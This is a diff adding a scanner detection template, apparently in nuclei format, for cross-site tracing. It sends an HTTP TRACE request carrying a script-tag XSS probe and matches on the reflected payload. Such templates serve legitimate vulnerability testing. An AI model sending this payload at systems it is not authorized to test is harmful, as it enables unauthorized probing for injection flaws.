@@ -1,0 +1,46 @@
+id: cross-site-tracing-xss
+name: Cross Site Tracing - Cross-Site Scripting
+author: ritikchaddha
+severity: low
+description: Cross-site scripting vulnerability was discovered via HTTP TRACE method reflection. The TRACE method reflects the request body back in the response, which can beexploited for XSS attacks when user input is reflected without proper sanitization.
+tags:
+- xss
+- trace
+- generic
+- vuln
+- nuclei
+references:
+- https://medium.com/@tushar_rs_/cross-site-tracing-attack-xst-5aa519658b7a
+- https://www.owasp.org/index.php/Cross_Site_Tracing
+info:
+  cwe-id: CWE-80
+  imported-from: nuclei
+requests:
+- raw:
+  - 'TRACE / HTTP/1.1
+
+    Host: {{Host}}
+
+    Header: <script>alert(document.domain)</script>
+
+
+    <script>alert(document.domain)</script>'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    part: all
+    words:
+    - 'Header: <script>alert(document.domain)</script>'
+    - TRACE
+    case-insensitive: true
+  - type: word
+    part: header
+    words:
+    - text/html
+    - message/http
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
